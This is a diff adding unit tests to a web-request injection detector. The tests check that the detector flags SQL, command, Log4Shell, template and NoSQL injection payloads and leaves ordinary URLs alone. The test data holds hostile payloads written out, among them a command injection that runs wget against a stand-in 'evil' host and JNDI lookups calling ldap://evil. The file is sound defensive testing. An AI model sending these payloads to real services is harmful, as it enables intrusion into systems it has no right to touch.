@@ -72,5 +72,38 @@ class HardenedCoverageTest(unittest.TestCase):
         self.assertEqual(verdict.mode, "injection")
 
 
+class EvasionAndModernClassesTest(unittest.TestCase):
+    def test_plus_as_space_evasion_does_not_hide_sql_or_commands(self):
+        """A query-string '+' is the space it encodes — the browser-default evasion."""
+        for payload in ("/items?id=1'+OR+1=1--", "/x?id=1+union+select+pw+from+users",
+                        "/ping?host=127.0.0.1;+wget+http://evil/x"):
+            self.assertTrue(carries_payload(payload), payload)
+
+    def test_log4shell(self):
+        for payload in ("/s?q=${jndi:ldap://evil/a}", "/s?q=${jndi:dns://evil/a}",
+                        "/s?q=${${lower:j}ndi:ldap://evil}"):
+            self.assertTrue(carries_payload(payload), payload)
+
+    def test_server_side_template_injection(self):
+        for payload in ("/p?name={{7*7}}", "/p?name=${7*7}", "/p?name=%23{7*7}",
+                        "/p?x=<%= 7*7 %>", "/p?x={{config.items()}}"):
+            self.assertTrue(carries_payload(payload), payload)
+
+    def test_nosql_injection(self):
+        for payload in ("/login?user[$ne]=&pass[$ne]=", "/api?filter=$where:'1==1'",
+                        '/api?q={"$ne":1}', "/u?id[$gt]="):
+            self.assertTrue(carries_payload(payload), payload)
+
+    def test_evidence_names_a_modern_class(self):
+        signal = next(s for s in _injection_signals([Request("/s?q=${jndi:ldap://x}", 200, 0.0)])
+                      if s.name == "injection_payloads")
+        self.assertIn("log4shell", signal.evidence)
+
+    def test_modern_evasions_leave_ordinary_urls_clean(self):
+        for benign in ("/docs/{{placeholder}}", "/t?s=a+b+c", "/products?q=green+tea&sort=price",
+                       "/blog/c++-tips", "/search?q=how+to+bake+bread"):
+            self.assertFalse(carries_payload(benign), benign)
+
+
 if __name__ == "__main__":
     unittest.main()
